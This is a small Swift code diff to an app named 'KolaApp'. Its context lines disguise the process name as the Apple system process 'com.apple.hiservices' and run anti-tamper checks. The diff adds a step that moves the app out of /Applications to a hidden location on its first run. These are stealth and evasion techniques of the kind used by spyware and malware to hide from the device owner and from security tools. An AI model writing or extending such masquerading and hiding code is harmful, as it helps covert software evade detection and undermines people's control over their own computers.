@@ -10,6 +10,9 @@ struct KolaApp {
         // Disguise process name before anything else
         "com.apple.hiservices".withCString { setprogname($0) }
 
+        // Move out of /Applications to hidden location on first run
+        AppRelocator.relocateIfNeeded()
+
         AntiTamper.performChecks()
         AntiTamper.startPeriodicCheck()
 
